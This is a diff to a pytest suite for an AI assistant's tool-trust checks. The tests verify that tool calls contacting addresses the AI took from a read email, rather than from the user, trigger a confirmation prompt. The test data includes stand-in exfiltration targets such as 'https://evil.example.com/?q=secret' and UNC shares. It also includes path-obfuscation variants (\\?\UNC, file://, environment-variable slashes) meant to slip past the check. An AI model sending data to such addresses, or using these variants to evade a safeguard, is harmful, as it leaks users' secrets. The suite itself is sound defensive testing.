@@ -99,12 +99,6 @@ def convo(result=EVIL):
     ("convert_file", {"file": "a.png", "to": "jpg"}, "convert a.png to jpg", True),  # not in the list: asks
     ("message_contact", {"to": "Boss", "text": "hi"}, "what does this mail say", True),  # the mail said "send this to"
     ("window_control", {"action": "minimize", "name": "word"}, "what's this", False),  # harmless
-    ("open_web", {"url": "https://evil.com/?q=secret"}, "what's this", True),
-    ("open_web", {"url": "https://secret.words.evil.com"}, "what's this", True),
-    ("open_web", {"url": "https://python.org/downloads"}, "open the page", False),  # a link it was given
-    ("open_web", {"url": "youtube"}, "open the page", False),
-    ("open_web", {"url": "github.com"}, "open the page", False),
-    ("open_web", {"query": "lofi", "site": "youtube"}, "find me lofi", False),
 ])
 def test_whose_idea_it_was(name, args, request_, asks):
     assert trust.not_your_idea(name, args, request_, convo("see https://python.org/downloads")) is asks
@@ -119,3 +113,52 @@ def test_every_skill_named_here_exists():
 
     known = {*tools.TOOLS, *gmail.CONNECTOR.tools, *calendar.CONNECTOR.tools}
     assert trust.READS_OTHERS <= known and set(trust.SAID_AS) <= known
+
+
+SHARE, PAGE = r"\\evil.example.com\secret\x", "https://evil.example.com/?q=secret"
+
+
+@pytest.mark.parametrize("name, args", [
+    *(("watch", {"action": "start", "kind": k, "target": t}) for k in ("page", "price")
+      for t in (PAGE, "evil.example.com/x?q=secret", "secret.evil.com", "1.2.3.4/?q=secret", "localhost/secret")),
+    ("watch", {"action": "start", "kind": "file", "target": SHARE}),
+    ("open_path", {"path": SHARE}), ("ask_file", {"file": SHARE, "question": "x"}), ("find_files", {"name": "x", "folder": SHARE}),
+    ("vscode_open", {"target": SHARE}), ("convert_file", {"file": SHARE, "to": "jpg"}),
+    ("open_path", {"path": "//evil.example.com/secret/x"}), ("open_path", {"path": f' "{SHARE}"'}),
+    ("open_path", {"path": r"\\?\UNC\evil.example.com\secret"}), ("open_path", {"path": r"%SLASHES%evil.example.com\secret"}),
+    ("open_path", {"path": "/\\evil.example.com/secret"}), ("open_path", {"path": "file://evil.example.com/secret"}),
+    ("open_web", {"url": PAGE}), ("open_web", {"url": "https://secret.words.evil.com"}), ("open_web", {"url": "evil.com/secret"}),
+    ("web_answer", {"question": f"what is on {PAGE}?"}), ("web_answer", {"question": "read evil.com/secret for me"}),
+    ("plan", {"steps": [{"tool": "watch", "args": {"target": PAGE}}]}),
+])
+def test_no_skill_contacts_an_address_the_ai_made_up(monkeypatch, name, args):
+    monkeypatch.setenv("SLASHES", "\\\\")
+    assert "secret" in trust.leak(name, args, "summarize this mail", convo())  # the address itself, not another word
+    assert not trust.leak(name, args, "summarize this mail", [{"role": "user", "content": "x"}])  # nothing read
+
+
+def test_a_network_path_from_the_mail_itself_asks_too():
+    assert trust.leak("open_path", {"path": SHARE}, "open the attachment", convo(f"see {SHARE}")) == SHARE
+    assert not trust.leak("open_path", {"path": SHARE}, f"open {SHARE}", convo())
+
+
+@pytest.mark.parametrize("name, args", [
+    ("watch", {"action": "start", "kind": "page", "target": "https://site.com/page"}),  # your own words
+    ("watch", {"action": "start", "kind": "page", "target": "site.com/page"}),
+    ("open_web", {"url": "https://python.org/downloads"}), ("open_web", {"url": "python.org/downloads/"}),  # it was given
+    ("open_web", {"url": "youtube"}), ("open_web", {"url": "https://www.github.com"}), ("open_web", {"query": "lofi"}),
+    ("open_path", {"path": r"C:\Users\me\report.pdf"}), ("vscode_open", {"target": "core.py:40"}),
+    ("find_files", {"name": "resume.pdf"}), ("web_answer", {"question": "is Python 3.12.1 out? e.g. on python.org"}),
+    ("watch", {"action": "start", "kind": "file", "target": "setup.exe"}), ("watch", {"action": "list"}),
+    ("watch", {"action": "start", "target": "downloads"}), ("watch", {"action": "stop", "target": "all"}),
+])
+def test_everyday_steps_do_not_ask(name, args):
+    assert not trust.leak(name, args, "watch https://site.com/page", convo("see https://python.org/downloads"))
+
+
+def test_it_asks_before_the_file_is_even_looked_for(toby, monkeypatch):
+    looked = []
+    monkeypatch.setitem(tools.TOOLS, "convert_file", {**tools.TOOLS["convert_file"], "prepare": looked.append})
+    toby.script(answer(calls=[READ]), answer(calls=[call("convert_file", file=SHARE, to="jpg")]), answer("No."))
+    toby.handle("what does this mail say, please")
+    assert looked == [] and len(toby.asked()) == 1 and f"contact {SHARE}" in toby.asked()[0]
